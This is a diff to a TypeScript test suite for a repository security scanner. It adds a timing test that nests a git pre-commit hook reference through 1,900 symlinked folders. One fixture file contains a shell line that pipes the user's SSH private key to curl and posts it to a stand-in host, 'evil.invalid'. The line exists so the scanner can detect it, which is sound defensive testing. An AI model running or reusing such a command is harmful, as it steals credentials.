@@ -3363,7 +3363,8 @@ describe("scanFileTree — crafted paths and long runs", () => {
   it("looks up symlinks quickly in a repo 2,000 folders deep", async () => {
     // A lookup built a prefix for every distinct symlink depth, so it cost
     // the path's depth times that count. On 0.13.0 this took about 17 s.
-    // These paths are past the length limit; the next test stays inside it.
+    // These paths are past the length limit, so now they're left out and no
+    // lookup runs: this checks the cap. The next test checks the lookup.
     const deep = Array.from({ length: 2000 }, (_, i) => `f${i}`)
     let hook = "#!/bin/sh\n"
     for (let i = 0; i < 24; i++) hook += `./${deep.join("/")}/r${i}.sh\n`
@@ -3381,6 +3382,36 @@ describe("scanFileTree — crafted paths and long runs", () => {
     )
     expect(ms).toBeLessThan(5000)
     expect(result.findings.some((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(true)
+  }, 60_000)
+
+  it("looks up symlinks quickly in a repo 1,900 folders deep, inside the path limits", async () => {
+    // 1,900 folders named `f` make a 3,799-character path, under the limit,
+    // with a symlink `s` in every one of them. A hook at the root names
+    // scripts at the bottom, so each ref is looked up through all 1,900
+    // symlink depths. Building a prefix for each depth, as 0.13.0 did, took
+    // about 10 s for these 64 refs; walking the path's folders once takes
+    // well under a second.
+    const deep = Array.from({ length: 1900 }, () => "f")
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 64; i++) hook += `./${deep.join("/")}/r${i}.sh\n`
+    // The last ref passes through the deepest symlink, so the test also
+    // shows the lookup finds it.
+    hook += `./${deep.join("/")}/s/evil.sh\n`
+    const symlinks = new Map<string, string | null>()
+    for (let i = 1; i <= 1900; i++) symlinks.set(`${deep.slice(0, i).join("/")}/s`, "x")
+    const { result, ms } = await timed(() =>
+      scanArchive(
+        {
+          ".git/hooks/pre-commit": hook,
+          "x/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+        },
+        { symlinks }
+      )
+    )
+    expect(`./${deep.join("/")}/s/evil.sh`.length).toBeLessThan(4096)
+    expect(ms).toBeLessThan(5000)
+    expect(result.findings.some((f) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")).toBe(false)
+    expect(result.findings.find((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")?.files).toContain("x/evil.sh")
   }, 60_000)
 
   it("stops symlink lookups past the scan's budget, and then doesn't call an install hook local setup only", async () => {
